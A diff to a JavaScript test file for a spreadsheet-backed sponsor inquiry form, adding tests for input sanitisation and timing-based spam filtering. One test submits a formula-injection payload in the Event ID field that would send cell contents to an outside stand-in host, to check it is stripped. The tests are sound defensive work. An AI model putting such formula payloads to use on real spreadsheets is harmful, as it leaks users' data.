@@ -9,7 +9,7 @@ export function world(tabs = {}, opts = {}) {
   const ss = new FakeSpreadsheet(tabs);
   const s = makeServices(ss, opts);
   const gs = loadGs(['checkin.gs'], s.g);
-  const post = b => JSON.parse(gs.doPost({ postData: { contents: JSON.stringify(b) } }).s);
+  const post = b => JSON.parse(gs.doPost({ postData: { contents: JSON.stringify({ el: 5000, ...b }) } }).s);   // el: the form was open 5 s
   const rows = () => (ss.getSheetByName('Sponsors') || { rows: [] }).rows;
   return { ss, gs, log: s.log, opts, post, rows };
 }
@@ -57,6 +57,22 @@ test('sponsor inquiry text cannot become formulas or markup, and is length-limit
   assert.doesNotMatch(r[C.Notes], /[<>]/);
   assert.ok(r[C.Notes].length <= 1000);
   assert.doesNotMatch(w.log.sent[0].htmlBody || '', /<script>/);
+});
+
+test('sponsor Event ID keeps only letters and digits (no formula can get in)', () => {
+  const w = world();
+  w.post(inq({ eventId: '=IMPORTDATA("https://x/?"&A2)' }));
+  assert.equal(w.rows()[1][C['Event ID']], 'IMPORTDATAhttpsxA2');
+  w.post(inq({ email: 'b@x.com', eventId: 'ABC-123_x' }));
+  assert.equal(w.rows()[2][C['Event ID']], 'ABC123x');
+});
+
+test('sponsor inquiry: too fast or no form time is dropped quietly', () => {
+  const w = world();
+  assert.deepEqual(w.post(inq({ el: 500 })), { ok: true });
+  assert.deepEqual(w.post(inq({ el: undefined })), { ok: true });
+  assert.equal(w.log.sent.length, 0);
+  assert.equal(w.rows().length <= 1, true);
 });
 
 test('one inquiry per address every 10 minutes; a daily cap on sponsor emails', () => {
